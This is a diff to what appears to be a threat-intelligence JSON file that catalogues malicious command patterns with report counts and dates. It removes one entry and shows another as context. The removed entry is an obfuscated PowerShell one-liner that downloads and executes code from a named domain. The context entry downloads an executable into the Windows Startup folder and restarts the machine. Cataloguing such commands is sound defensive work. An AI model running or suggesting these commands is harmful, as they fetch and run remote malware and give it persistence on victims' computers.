@@ -1180,19 +1180,6 @@
     ]
   },
   {
-    "Pattern": "powershell \"switch($true){default{&($($lc='';foreach($u in 105,101,120){$lc=$lc+[char]$u};$lc)) $(&('ir'+'m') 'apqiwg.com/z9xX')}}\"",
-    "DistinctPayloadCount": 1,
-    "ReportCount": 1,
-    "FirstSeen": "2026-11-25T13:21:22.502000+00:00",
-    "LastSeen": "2026-11-25T13:21:22.502000+00:00",
-    "ReportIds": [
-      "cmww5jriw0g6q0nml8w3skc6t"
-    ],
-    "PayloadExamples": [
-      "powershell \"switch($true){default{&($($lc='';foreach($u in 105,101,120){$lc=$lc+[char]$u};$lc)) $(&('ir'+'m') 'apqiwg[.]com/z9xX')}}\""
-    ]
-  },
-  {
     "Pattern": "powershell -NoExit -Command \"Invoke-WebRequest '<URL>' -OutFile (Join-Path $env:APPDATA 'Microsoft/Windows/Start Menu/Programs/Startup/iwin.exe');Restart-Computer;Write-Host ''\"",
     "DistinctPayloadCount": 1,
     "ReportCount": 1,
